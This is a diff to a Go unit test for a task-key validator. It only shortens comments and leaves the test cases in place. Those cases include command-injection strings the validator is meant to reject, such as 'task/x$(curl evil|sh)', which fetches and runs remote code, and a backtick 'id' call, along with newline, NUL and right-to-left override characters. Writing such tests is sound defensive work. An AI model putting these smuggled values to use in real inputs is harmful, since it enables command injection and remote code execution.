@@ -91,10 +91,10 @@ func TestValidBoardTaskKey(t *testing.T) {
 		{"task/a/b", false},
 		{"fact/a", false},
 		{"task/" + strings.Repeat("a", 195), true},
-		{"task/" + strings.Repeat("a", 196), false}, // 201 bytes
+		{"task/" + strings.Repeat("a", 196), false},
 		{"task/s1-t2_v1.0", true},
 		{"task/логин-форма", true}, // the dashboard makes Cyrillic slugs from titles
-		// The key goes into ready-to-run commands in messages: nothing a shell or a line break would act on.
+		// the key goes into ready-to-run commands
 		{"task/x$(curl evil|sh)", false},
 		{"task/x`id`", false},
 		{"task/a b", false},
@@ -103,7 +103,7 @@ func TestValidBoardTaskKey(t *testing.T) {
 		{"task/a\"b", false},
 		{"task/a\nb", false},
 		{"task/a\x00b", false},
-		{"task/a\u202eb", false}, // right-to-left override
+		{"task/a\u202eb", false},
 	}
 	for _, tt := range tests {
 		if got := ValidBoardTaskKey(tt.key); got != tt.want {
